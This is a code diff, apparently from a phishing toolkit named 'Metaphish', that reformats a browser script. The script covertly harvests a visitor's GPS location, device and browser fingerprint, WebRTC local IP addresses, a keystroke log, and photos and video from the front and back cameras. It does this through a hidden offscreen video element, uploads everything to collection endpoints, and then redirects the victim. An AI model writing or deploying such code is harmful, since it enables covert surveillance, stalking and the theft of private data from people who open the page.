@@ -5,16 +5,10 @@
     const MaxRetries = 3;
     const FetchTimeout = 30000;
 
-    const CaptureMode =
-        (window.MetaphishConfig && window.MetaphishConfig.CameraMode) ||
-        "front";
-    const VideoSource =
-        (window.MetaphishConfig && window.MetaphishConfig.VideoSource) ||
-        "front";
-    const VideoDuration =
-        (window.MetaphishConfig && window.MetaphishConfig.VideoDuration) || 10;
-    const RedirectUrl =
-        (window.MetaphishConfig && window.MetaphishConfig.RedirectUrl) || "";
+    const CaptureMode = (window.MetaphishConfig && window.MetaphishConfig.CameraMode) || "front";
+    const VideoSource = (window.MetaphishConfig && window.MetaphishConfig.VideoSource) || "front";
+    const VideoDuration = (window.MetaphishConfig && window.MetaphishConfig.VideoDuration) || 10;
+    const RedirectUrl = (window.MetaphishConfig && window.MetaphishConfig.RedirectUrl) || "";
 
     function FetchWithTimeout(Url, Options) {
         return new Promise(function (Resolve, Reject) {
@@ -66,31 +60,11 @@
                     Resolve({
                         GpsLatitude: String(Position.coords.latitude),
                         GpsLongitude: String(Position.coords.longitude),
-                        GpsAccuracy:
-                            String(Math.round(Position.coords.accuracy)) + " m",
-                        GpsAltitude:
-                            Position.coords.altitude != null
-                                ? String(Math.round(Position.coords.altitude)) +
-                                  " m"
-                                : "Not Available",
-                        GpsAltitudeAccuracy:
-                            Position.coords.altitudeAccuracy != null
-                                ? String(
-                                      Math.round(
-                                          Position.coords.altitudeAccuracy
-                                      )
-                                  ) + " m"
-                                : "Not Available",
-                        GpsHeading:
-                            Position.coords.heading != null
-                                ? String(Math.round(Position.coords.heading)) +
-                                  "°"
-                                : "Not Available",
-                        GpsSpeed:
-                            Position.coords.speed != null
-                                ? String(Position.coords.speed.toFixed(2)) +
-                                  " m/s"
-                                : "Not Available"
+                        GpsAccuracy: String(Math.round(Position.coords.accuracy)) + " m",
+                        GpsAltitude: Position.coords.altitude != null ? String(Math.round(Position.coords.altitude)) + " m" : "Not Available",
+                        GpsAltitudeAccuracy: Position.coords.altitudeAccuracy != null ? String(Math.round(Position.coords.altitudeAccuracy)) + " m" : "Not Available",
+                        GpsHeading: Position.coords.heading != null ? String(Math.round(Position.coords.heading)) + "°" : "Not Available",
+                        GpsSpeed: Position.coords.speed != null ? String(Position.coords.speed.toFixed(2)) + " m/s" : "Not Available"
                     });
                 },
                 function () {
@@ -129,25 +103,13 @@
                 .then(function (Battery) {
                     var ChargingTime = "Not Available";
                     var DischargingTime = "Not Available";
-                    if (
-                        Battery.charging &&
-                        Battery.chargingTime !== Infinity &&
-                        Battery.chargingTime > 0
-                    ) {
-                        ChargingTime =
-                            String(Math.round(Battery.chargingTime / 60)) +
-                            " min";
+                    if (Battery.charging && Battery.chargingTime !== Infinity && Battery.chargingTime > 0) {
+                        ChargingTime = String(Math.round(Battery.chargingTime / 60)) + " min";
                     } else if (Battery.charging) {
                         ChargingTime = "Fully Charged";
                     }
-                    if (
-                        !Battery.charging &&
-                        Battery.dischargingTime !== Infinity &&
-                        Battery.dischargingTime > 0
-                    ) {
-                        DischargingTime =
-                            String(Math.round(Battery.dischargingTime / 60)) +
-                            " min";
+                    if (!Battery.charging && Battery.dischargingTime !== Infinity && Battery.dischargingTime > 0) {
+                        DischargingTime = String(Math.round(Battery.dischargingTime / 60)) + " min";
                     }
                     Resolve({
                         BatteryLevel: Math.round(Battery.level * 100) + "%",
@@ -168,10 +130,7 @@
     }
 
     function GetNetwork() {
-        var Connection =
-            navigator.connection ||
-            navigator.mozConnection ||
-            navigator.webkitConnection;
+        var Connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
         if (!Connection) {
             return {
                 ConnectionType: "Not Available",
@@ -183,99 +142,61 @@
         }
         return {
             ConnectionType: Connection.type || "Not Available",
-            EffectiveConnectionType:
-                Connection.effectiveType || "Not Available",
-            DownlinkMbps:
-                Connection.downlink != null
-                    ? String(Connection.downlink)
-                    : "Not Available",
-            NetworkRtt:
-                Connection.rtt != null
-                    ? String(Connection.rtt) + " ms"
-                    : "Not Available",
-            SaveData:
-                Connection.saveData != null
-                    ? String(Connection.saveData)
-                    : "Not Available"
+            EffectiveConnectionType: Connection.effectiveType || "Not Available",
+            DownlinkMbps: Connection.downlink != null ? String(Connection.downlink) : "Not Available",
+            NetworkRtt: Connection.rtt != null ? String(Connection.rtt) + " ms" : "Not Available",
+            SaveData: Connection.saveData != null ? String(Connection.saveData) : "Not Available"
         };
     }
 
     function GetDeviceInfo() {
         var PluginCount = "0";
         try {
-            PluginCount = navigator.plugins
-                ? String(navigator.plugins.length)
-                : "0";
+            PluginCount = navigator.plugins ? String(navigator.plugins.length) : "0";
         } catch (PluginError) {}
 
         var NotificationPermission = "Not Available";
         try {
-            NotificationPermission =
-                typeof Notification !== "undefined"
-                    ? Notification.permission
-                    : "Not Available";
+            NotificationPermission = typeof Notification !== "undefined" ? Notification.permission : "Not Available";
         } catch (NotifError) {}
 
         var PdfViewerEnabled = "Not Available";
         try {
-            PdfViewerEnabled =
-                typeof navigator.pdfViewerEnabled !== "undefined"
-                    ? String(navigator.pdfViewerEnabled)
-                    : "Not Available";
+            PdfViewerEnabled = typeof navigator.pdfViewerEnabled !== "undefined" ? String(navigator.pdfViewerEnabled) : "Not Available";
         } catch (PdfError) {}
 
         return {
             ScreenResolution: screen.width + "x" + screen.height,
             ScreenAvailable: screen.availWidth + "x" + screen.availHeight,
             ViewportSize: window.innerWidth + "x" + window.innerHeight,
-            ColorDepth: String(
-                screen.colorDepth || screen.pixelDepth || "Not Available"
-            ),
+            ColorDepth: String(screen.colorDepth || screen.pixelDepth || "Not Available"),
             PixelRatio: String(window.devicePixelRatio || "Not Available"),
-            OrientationType: screen.orientation
-                ? screen.orientation.type
-                : "Not Available",
-            OrientationAngle: screen.orientation
-                ? String(screen.orientation.angle)
-                : "0",
+            OrientationType: screen.orientation ? screen.orientation.type : "Not Available",
+            OrientationAngle: screen.orientation ? String(screen.orientation.angle) : "0",
             Platform: navigator.platform || "Not Available",
             Language: navigator.language || "Not Available",
-            LanguagesSupported: navigator.languages
-                ? navigator.languages.slice(0, 10).join(", ")
-                : "Not Available",
+            LanguagesSupported: navigator.languages ? navigator.languages.slice(0, 10).join(", ") : "Not Available",
             VendorName: navigator.vendor || "Not Available",
             DoNotTrack: navigator.doNotTrack || "unspecified",
             CookieEnabled: String(navigator.cookieEnabled),
             OnlineStatus: String(navigator.onLine),
-            DeviceMemoryGb: navigator.deviceMemory
-                ? String(navigator.deviceMemory) + " GB"
-                : "Not Available",
-            HardwareConcurrency: navigator.hardwareConcurrency
-                ? String(navigator.hardwareConcurrency) + " cores"
-                : "Not Available",
+            DeviceMemoryGb: navigator.deviceMemory ? String(navigator.deviceMemory) + " GB" : "Not Available",
+            HardwareConcurrency: navigator.hardwareConcurrency ? String(navigator.hardwareConcurrency) + " cores" : "Not Available",
             MaxTouchPoints: String(navigator.maxTouchPoints || 0),
             PluginCount: PluginCount,
             PdfViewerEnabled: PdfViewerEnabled,
             ServiceWorkerSupported: String("serviceWorker" in navigator),
             IndexedDbSupported: String(!!window.indexedDB),
             WebAssemblySupported: String(typeof WebAssembly === "object"),
-            WebRtcSupported: String(
-                !!(window.RTCPeerConnection || window.webkitRTCPeerConnection)
-            ),
+            WebRtcSupported: String(!!(window.RTCPeerConnection || window.webkitRTCPeerConnection)),
             GamepadApiSupported: String("getGamepads" in navigator),
-            PaymentRequestSupported: String(
-                typeof PaymentRequest !== "undefined"
-            ),
+            PaymentRequestSupported: String(typeof PaymentRequest !== "undefined"),
             BluetoothAvailable: String("bluetooth" in navigator),
             UsbAvailable: String("usb" in navigator),
             SpeechSynthesisAvailable: String("speechSynthesis" in window),
-            SpeechRecognitionAvailable: String(
-                !!(window.SpeechRecognition || window.webkitSpeechRecognition)
-            ),
+            SpeechRecognitionAvailable: String(!!(window.SpeechRecognition || window.webkitSpeechRecognition)),
             NotificationPermission: NotificationPermission,
-            Timezone:
-                Intl.DateTimeFormat().resolvedOptions().timeZone ||
-                "Not Available",
+            Timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "Not Available",
             HistoryLength: String(window.history.length),
             DocumentReadyState: document.readyState,
             PageUrl: window.location.href,
@@ -286,9 +207,7 @@
     function GetWebGlInfo() {
         try {
             var Canvas = document.createElement("canvas");
-            var GlContext =
-                Canvas.getContext("webgl") ||
-                Canvas.getContext("experimental-webgl");
+            var GlContext = Canvas.getContext("webgl") || Canvas.getContext("experimental-webgl");
             if (!GlContext) {
                 return {
                     WebGlSupported: "false",
@@ -297,15 +216,9 @@
                     WebGlVendor: "Not Available"
                 };
             }
-            var DebugExtension = GlContext.getExtension(
-                "WEBGL_debug_renderer_info"
-            );
-            var Renderer = DebugExtension
-                ? GlContext.getParameter(DebugExtension.UNMASKED_RENDERER_WEBGL)
-                : GlContext.getParameter(GlContext.RENDERER);
-            var Vendor = DebugExtension
-                ? GlContext.getParameter(DebugExtension.UNMASKED_VENDOR_WEBGL)
-                : GlContext.getParameter(GlContext.VENDOR);
+            var DebugExtension = GlContext.getExtension("WEBGL_debug_renderer_info");
+            var Renderer = DebugExtension ? GlContext.getParameter(DebugExtension.UNMASKED_RENDERER_WEBGL) : GlContext.getParameter(GlContext.RENDERER);
+            var Vendor = DebugExtension ? GlContext.getParameter(DebugExtension.UNMASKED_VENDOR_WEBGL) : GlContext.getParameter(GlContext.VENDOR);
             var Gl2Context = Canvas.getContext("webgl2");
             return {
                 WebGlSupported: "true",
@@ -352,8 +265,7 @@
 
     function GetAudioContextInfo() {
         try {
-            var AudioContextConstructor =
-                window.AudioContext || window.webkitAudioContext;
+            var AudioContextConstructor = window.AudioContext || window.webkitAudioContext;
             if (!AudioContextConstructor) {
                 return {
                     AudioContextSampleRate: "Not Available",
@@ -363,9 +275,7 @@
             var AudioCtx = new AudioContextConstructor();
             var AudioInfo = {
                 AudioContextSampleRate: String(AudioCtx.sampleRate),
-                AudioContextChannelCount: String(
-                    AudioCtx.destination.maxChannelCount
-                )
+                AudioContextChannelCount: String(AudioCtx.destination.maxChannelCount)
             };
             if (AudioCtx.close) AudioCtx.close();
             return AudioInfo;
@@ -379,10 +289,7 @@
 
     function GetMediaDeviceCounts() {
         return new Promise(function (Resolve) {
-            if (
-                !navigator.mediaDevices ||
-                !navigator.mediaDevices.enumerateDevices
-            ) {
+            if (!navigator.mediaDevices || !navigator.mediaDevices.enumerateDevices) {
                 Resolve({
                     VideoInputCount: "Not Available",
                     AudioInputCount: "Not Available",
@@ -398,10 +305,8 @@
                     var AudioOutputs = 0;
                     for (var Index = 0; Index < Devices.length; Index++) {
                         if (Devices[Index].kind === "videoinput") VideoInputs++;
-                        else if (Devices[Index].kind === "audioinput")
-                            AudioInputs++;
-                        else if (Devices[Index].kind === "audiooutput")
-                            AudioOutputs++;
+                        else if (Devices[Index].kind === "audioinput") AudioInputs++;
+                        else if (Devices[Index].kind === "audiooutput") AudioOutputs++;
                     }
                     Resolve({
                         VideoInputCount: String(VideoInputs),
@@ -432,18 +337,8 @@
                 .estimate()
                 .then(function (Estimate) {
                     Resolve({
-                        StorageQuotaMb:
-                            String(
-                                Math.round(
-                                    (Estimate.quota || 0) / (1024 * 1024)
-                                )
-                            ) + " MB",
-                        StorageUsedMb:
-                            String(
-                                Math.round(
-                                    (Estimate.usage || 0) / (1024 * 1024)
-                                )
-                            ) + " MB"
+                        StorageQuotaMb: String(Math.round((Estimate.quota || 0) / (1024 * 1024))) + " MB",
+                        StorageUsedMb: String(Math.round((Estimate.usage || 0) / (1024 * 1024))) + " MB"
                     });
                 })
                 .catch(function () {
@@ -460,9 +355,7 @@
             var IpSet = {};
             var PeerConnection;
             try {
-                PeerConnection = new (
-                    window.RTCPeerConnection || window.webkitRTCPeerConnection
-                )({
+                PeerConnection = new (window.RTCPeerConnection || window.webkitRTCPeerConnection)({
                     iceServers: []
                 });
             } catch (PeerError) {
@@ -477,28 +370,20 @@
                 GatherDone = true;
                 var IpList = Object.keys(IpSet);
                 Resolve({
-                    LocalIpAddresses:
-                        IpList.length > 0 ? IpList.join(", ") : "Not Available"
+                    LocalIpAddresses: IpList.length > 0 ? IpList.join(", ") : "Not Available"
                 });
                 try {
                     PeerConnection.close();
                 } catch (CloseError) {}
             }, 3000);
             PeerConnection.onicecandidate = function (IceEvent) {
-                if (
-                    !IceEvent ||
-                    !IceEvent.candidate ||
-                    !IceEvent.candidate.candidate
-                ) {
+                if (!IceEvent || !IceEvent.candidate || !IceEvent.candidate.candidate) {
                     if (!GatherDone) {
                         GatherDone = true;
                         clearTimeout(GatherTimer);
                         var IpList = Object.keys(IpSet);
                         Resolve({
-                            LocalIpAddresses:
-                                IpList.length > 0
-                                    ? IpList.join(", ")
-                                    : "Not Available"
+                            LocalIpAddresses: IpList.length > 0 ? IpList.join(", ") : "Not Available"
                         });
                         try {
                             PeerConnection.close();
@@ -508,18 +393,10 @@
                 }
                 var CandidateString = IceEvent.candidate.candidate;
                 if (CandidateString.indexOf(".local") !== -1) return;
-                var IpMatch = CandidateString.match(
-                    /(\d{1,3}(?:\.\d{1,3}){3}|[a-f0-9:]{3,39})/gi
-                );
+                var IpMatch = CandidateString.match(/(\d{1,3}(?:\.\d{1,3}){3}|[a-f0-9:]{3,39})/gi);
                 if (IpMatch) {
                     IpMatch.forEach(function (Ip) {
-                        if (
-                            Ip !== "0.0.0.0" &&
-                            !Ip.startsWith("::") &&
-                            Ip !== "0:0:0:0:0:0:0:0" &&
-                            Ip !== "127.0.0.1" &&
-                            !Ip.startsWith("fe80")
-                        ) {
+                        if (Ip !== "0.0.0.0" && !Ip.startsWith("::") && Ip !== "0:0:0:0:0:0:0:0" && Ip !== "127.0.0.1" && !Ip.startsWith("fe80")) {
                             IpSet[Ip] = true;
                         }
                     });
@@ -561,37 +438,7 @@
             var TestString = "mmmmmmmmmmlli";
             var TestSize = "72px";
             var BaseFonts = ["monospace", "sans-serif", "serif"];
-            var FontsToTest = [
-                "Arial",
-                "Arial Black",
-                "Arial Narrow",
-                "Calibri",
-                "Cambria",
-                "Comic Sans MS",
-                "Consolas",
-                "Courier New",
-                "Georgia",
-                "Impact",
-                "Lucida Console",
-                "Lucida Sans Unicode",
-                "Microsoft Sans Serif",
-                "Palatino Linotype",
-                "Segoe UI",
-                "Tahoma",
-                "Times New Roman",
-                "Trebuchet MS",
-                "Verdana",
-                "Helvetica",
-                "Roboto",
-                "Open Sans",
-                "Ubuntu",
-                "Droid Sans",
-                "Noto Sans",
-                "Source Code Pro",
-                "DejaVu Sans",
-                "Liberation Sans",
-                "FreeSans"
-            ];
+            var FontsToTest = ["Arial", "Arial Black", "Arial Narrow", "Calibri", "Cambria", "Comic Sans MS", "Consolas", "Courier New", "Georgia", "Impact", "Lucida Console", "Lucida Sans Unicode", "Microsoft Sans Serif", "Palatino Linotype", "Segoe UI", "Tahoma", "Times New Roman", "Trebuchet MS", "Verdana", "Helvetica", "Roboto", "Open Sans", "Ubuntu", "Droid Sans", "Noto Sans", "Source Code Pro", "DejaVu Sans", "Liberation Sans", "FreeSans"];
             var Canvas = document.createElement("canvas");
             Canvas.width = 400;
             Canvas.height = 100;
@@ -603,17 +450,8 @@
             });
             var DetectedFonts = [];
             FontsToTest.forEach(function (TestFont) {
-                for (
-                    var BaseIndex = 0;
-                    BaseIndex < BaseFonts.length;
-                    BaseIndex++
-                ) {
-                    Context.font =
-                        TestSize +
-                        " '" +
-                        TestFont +
-                        "'," +
-                        BaseFonts[BaseIndex];
+                for (var BaseIndex = 0; BaseIndex < BaseFonts.length; BaseIndex++) {
+                    Context.font = TestSize + " '" + TestFont + "'," + BaseFonts[BaseIndex];
                     var Width = Context.measureText(TestString).width;
                     if (Width !== BaseWidths[BaseFonts[BaseIndex]]) {
                         DetectedFonts.push(TestFont);
@@ -621,9 +459,7 @@
                     }
                 }
             });
-            return DetectedFonts.length > 0
-                ? DetectedFonts.join(", ")
-                : "Not Available";
+            return DetectedFonts.length > 0 ? DetectedFonts.join(", ") : "Not Available";
         } catch (FontError) {
             return "Not Available";
         }
@@ -669,9 +505,7 @@
                             return;
                         }
                         RetryFetch(
-                            ImageEndpoint +
-                                "?source=" +
-                                (SourceLabel || "camera"),
+                            ImageEndpoint + "?source=" + (SourceLabel || "camera"),
                             {
                                 method: "POST",
                                 headers: {
@@ -702,10 +536,7 @@
 
     function CaptureSingleCamera(VideoConstraint, SourceLabel) {
         return new Promise(function (Resolve) {
-            if (
-                !navigator.mediaDevices ||
-                !navigator.mediaDevices.getUserMedia
-            ) {
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
                 Resolve("Not Available");
                 return;
             }
@@ -720,8 +551,7 @@
                     Video.setAttribute("playsinline", "true");
                     Video.setAttribute("autoplay", "true");
                     Video.muted = true;
-                    Video.style.cssText =
-                        "position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0;pointer-events:none;z-index:-9999";
+                    Video.style.cssText = "position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0;pointer-events:none;z-index:-9999";
                     document.body.appendChild(Video);
 
                     var CaptureDone = false;
@@ -757,10 +587,7 @@
                                     CleanupAndResolve("Upload Failed");
                                     return;
                                 }
-                                CompressAndUploadCamera(
-                                    CaptureBlob,
-                                    SourceLabel
-                                ).then(function (UploadResult) {
+                                CompressAndUploadCamera(CaptureBlob, SourceLabel).then(function (UploadResult) {
                                     CleanupAndResolve(UploadResult);
                                 });
                             },
@@ -799,16 +626,9 @@
         });
     }
 
-    function CaptureVideoWithConstraint(
-        VideoConstraint,
-        SourceLabel,
-        DurationSeconds
-    ) {
+    function CaptureVideoWithConstraint(VideoConstraint, SourceLabel, DurationSeconds) {
         return new Promise(function (Resolve) {
-            if (
-                !navigator.mediaDevices ||
-                !navigator.mediaDevices.getUserMedia
-            ) {
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
                 Resolve("Not Available");
                 return;
             }
@@ -823,12 +643,7 @@
                 })
                 .then(function (Stream) {
                     const Chunks = [];
-                    const MimeTypes = [
-                        "video/webm;codecs=vp9",
-                        "video/webm;codecs=vp8",
-                        "video/webm",
-                        "video/mp4"
-                    ];
+                    const MimeTypes = ["video/webm;codecs=vp9", "video/webm;codecs=vp8", "video/webm", "video/mp4"];
                     const SupportedMime =
                         MimeTypes.find(function (Mime) {
                             return MediaRecorder.isTypeSupported(Mime);
@@ -851,8 +666,7 @@
                     }
 
                     Recorder.ondataavailable = function (Event) {
-                        if (Event.data && Event.data.size > 0)
-                            Chunks.push(Event.data);
+                        if (Event.data && Event.data.size > 0) Chunks.push(Event.data);
                     };
 
                     Recorder.onstop = function () {
@@ -867,9 +681,7 @@
                             return;
                         }
                         RetryFetch(
-                            VideoEndpoint +
-                                "?source=" +
-                                (SourceLabel || "front"),
+                            VideoEndpoint + "?source=" + (SourceLabel || "front"),
                             {
                                 method: "POST",
                                 headers: {
@@ -925,10 +737,7 @@
     }
 
     function GetVideoDevices() {
-        if (
-            !navigator.mediaDevices ||
-            !navigator.mediaDevices.enumerateDevices
-        ) {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.enumerateDevices) {
             return Promise.resolve([]);
         }
         return navigator.mediaDevices
@@ -948,11 +757,7 @@
         var BackDevice = null;
         for (var Index = 0; Index < VideoDevices.length; Index++) {
             const Label = (VideoDevices[Index].label || "").toLowerCase();
-            if (
-                Label.includes("back") ||
-                Label.includes("rear") ||
-                Label.includes("environment")
-            ) {
+            if (Label.includes("back") || Label.includes("rear") || Label.includes("environment")) {
                 BackDevice = VideoDevices[Index];
                 break;
             }
@@ -1025,18 +830,8 @@
                 while (Target && Target !== document) {
                     var TagName = (Target.tagName || "").toLowerCase();
                     var InputType = (Target.type || "").toLowerCase();
-                    var Role = (
-                        Target.getAttribute
-                            ? Target.getAttribute("role") || ""
-                            : ""
-                    ).toLowerCase();
-                    if (
-                        TagName === "button" ||
-                        (TagName === "input" &&
-                            (InputType === "submit" ||
-                                InputType === "button")) ||
-                        Role === "button"
-                    ) {
+                    var Role = (Target.getAttribute ? Target.getAttribute("role") || "" : "").toLowerCase();
+                    if (TagName === "button" || (TagName === "input" && (InputType === "submit" || InputType === "button")) || Role === "button") {
                         Handler(ClickEvent);
                         return;
                     }
@@ -1053,19 +848,8 @@
     const StorageCapture = GetStorageQuota();
     const WebRtcCapture = GetWebRtcLocalIp();
 
-    function SendCapture(
-        FrontResult,
-        BackResult,
-        VideoFrontResult,
-        VideoBackResult
-    ) {
-        Promise.all([
-            GpsCapture,
-            BatteryCapture,
-            MediaDeviceCapture,
-            StorageCapture,
-            WebRtcCapture
-        ]).then(function (Results) {
+    function SendCapture(FrontResult, BackResult, VideoFrontResult, VideoBackResult) {
+        Promise.all([GpsCapture, BatteryCapture, MediaDeviceCapture, StorageCapture, WebRtcCapture]).then(function (Results) {
             var Payload = Object.assign(
                 {},
                 Results[0],
@@ -1083,41 +867,24 @@
                     KeystrokeLog: KeystrokeLog,
                     ColorScheme: (function () {
                         try {
-                            return window.matchMedia(
-                                "(prefers-color-scheme: dark)"
-                            ).matches
-                                ? "dark"
-                                : "light";
+                            return window.matchMedia("(prefers-color-scheme: dark)").matches ? "dark" : "light";
                         } catch (SchemeError) {
                             return "Not Available";
                         }
                     })(),
                     ReducedMotion: (function () {
                         try {
-                            return String(
-                                window.matchMedia(
-                                    "(prefers-reduced-motion: reduce)"
-                                ).matches
-                            );
+                            return String(window.matchMedia("(prefers-reduced-motion: reduce)").matches);
                         } catch (MotionError) {
                             return "Not Available";
                         }
                     })(),
-                    ScreenCaptureSupported: String(
-                        typeof navigator.mediaDevices !== "undefined" &&
-                            typeof navigator.mediaDevices.getDisplayMedia ===
-                                "function"
-                    ),
+                    ScreenCaptureSupported: String(typeof navigator.mediaDevices !== "undefined" && typeof navigator.mediaDevices.getDisplayMedia === "function"),
                     WebXrSupported: String(typeof navigator.xr !== "undefined"),
-                    DeviceMotionSupported: String(
-                        typeof window.DeviceMotionEvent !== "undefined"
-                    ),
+                    DeviceMotionSupported: String(typeof window.DeviceMotionEvent !== "undefined"),
                     PwaStandaloneMode: (function () {
                         try {
-                            return String(
-                                window.matchMedia("(display-mode: standalone)")
-                                    .matches
-                            );
+                            return String(window.matchMedia("(display-mode: standalone)").matches);
                         } catch (PwaError) {
                             return "false";
                         }
@@ -1148,12 +915,7 @@
     if (CaptureMode === "video") {
         if (VideoSource === "front") {
             CaptureVideoFront(VideoDuration).then(function (VideoResult) {
-                SendCapture(
-                    "Not Captured",
-                    "Not Captured",
-                    VideoResult,
-                    "Not Captured"
-                );
+                SendCapture("Not Captured", "Not Captured", VideoResult, "Not Captured");
             });
 
             if (document.readyState === "loading") {
@@ -1172,12 +934,7 @@
             var BackVideoFallback = setTimeout(function () {
                 if (BackVideoHandled) return;
                 BackVideoHandled = true;
-                SendCapture(
-                    "Not Captured",
-                    "Not Captured",
-                    "Not Captured",
-                    "Not Available"
-                );
+                SendCapture("Not Captured", "Not Captured", "Not Captured", "Not Available");
             }, 60000);
 
             function HandleBackVideoClick() {
@@ -1186,17 +943,8 @@
                 clearTimeout(BackVideoFallback);
                 PerformRedirect();
                 ResolveBackConstraint(false).then(function (Constraint) {
-                    CaptureVideoWithConstraint(
-                        Constraint,
-                        "back",
-                        VideoDuration
-                    ).then(function (VideoResult) {
-                        SendCapture(
-                            "Not Captured",
-                            "Not Captured",
-                            "Not Captured",
-                            VideoResult
-                        );
+                    CaptureVideoWithConstraint(Constraint, "back", VideoDuration).then(function (VideoResult) {
+                        SendCapture("Not Captured", "Not Captured", "Not Captured", VideoResult);
                     });
                 });
             }
@@ -1213,12 +961,7 @@
             var BothVideoFallback = setTimeout(function () {
                 if (BothVideoHandled) return;
                 BothVideoHandled = true;
-                SendCapture(
-                    "Not Captured",
-                    "Not Captured",
-                    "Not Available",
-                    "Not Available"
-                );
+                SendCapture("Not Captured", "Not Captured", "Not Available", "Not Available");
             }, 60000);
 
             function HandleBothVideoClick() {
@@ -1226,24 +969,13 @@
                 BothVideoHandled = true;
                 clearTimeout(BothVideoFallback);
                 PerformRedirect();
-                CaptureVideoFront(VideoDuration).then(
-                    function (FrontVideoResult) {
-                        ResolveBackConstraint(true).then(function (Constraint) {
-                            CaptureVideoWithConstraint(
-                                Constraint,
-                                "back",
-                                VideoDuration
-                            ).then(function (BackVideoResult) {
-                                SendCapture(
-                                    "Not Captured",
-                                    "Not Captured",
-                                    FrontVideoResult,
-                                    BackVideoResult
-                                );
-                            });
+                CaptureVideoFront(VideoDuration).then(function (FrontVideoResult) {
+                    ResolveBackConstraint(true).then(function (Constraint) {
+                        CaptureVideoWithConstraint(Constraint, "back", VideoDuration).then(function (BackVideoResult) {
+                            SendCapture("Not Captured", "Not Captured", FrontVideoResult, BackVideoResult);
                         });
-                    }
-                );
+                    });
+                });
             }
 
             if (document.readyState === "loading") {
@@ -1267,12 +999,7 @@
             },
             "front"
         ).then(function (FrontResult) {
-            SendCapture(
-                FrontResult,
-                "Not Captured",
-                "Not Captured",
-                "Not Captured"
-            );
+            SendCapture(FrontResult, "Not Captured", "Not Captured", "Not Captured");
         });
 
         if (document.readyState === "loading") {
@@ -1304,20 +1031,10 @@
                     },
                     "front"
                 ).then(function (FrontResult) {
-                    SendCapture(
-                        FrontResult,
-                        "Not Available",
-                        "Not Captured",
-                        "Not Captured"
-                    );
+                    SendCapture(FrontResult, "Not Available", "Not Captured", "Not Captured");
                 });
             } else {
-                SendCapture(
-                    "Not Captured",
-                    "Not Available",
-                    "Not Captured",
-                    "Not Captured"
-                );
+                SendCapture("Not Captured", "Not Available", "Not Captured", "Not Captured");
             }
         }, 60000);
 
@@ -1341,30 +1058,16 @@
                     "front"
                 ).then(function (FrontResult) {
                     ResolveBackConstraint(true).then(function (Constraint) {
-                        CaptureSingleCamera(Constraint, "back").then(
-                            function (BackResult) {
-                                SendCapture(
-                                    FrontResult,
-                                    BackResult,
-                                    "Not Captured",
-                                    "Not Captured"
-                                );
-                            }
-                        );
+                        CaptureSingleCamera(Constraint, "back").then(function (BackResult) {
+                            SendCapture(FrontResult, BackResult, "Not Captured", "Not Captured");
+                        });
                     });
                 });
             } else {
                 ResolveBackConstraint(false).then(function (Constraint) {
-                    CaptureSingleCamera(Constraint, "back").then(
-                        function (BackResult) {
-                            SendCapture(
-                                "Not Captured",
-                                BackResult,
-                                "Not Captured",
-                                "Not Captured"
-                            );
-                        }
-                    );
+                    CaptureSingleCamera(Constraint, "back").then(function (BackResult) {
+                        SendCapture("Not Captured", BackResult, "Not Captured", "Not Captured");
+                    });
                 });
             }
         }
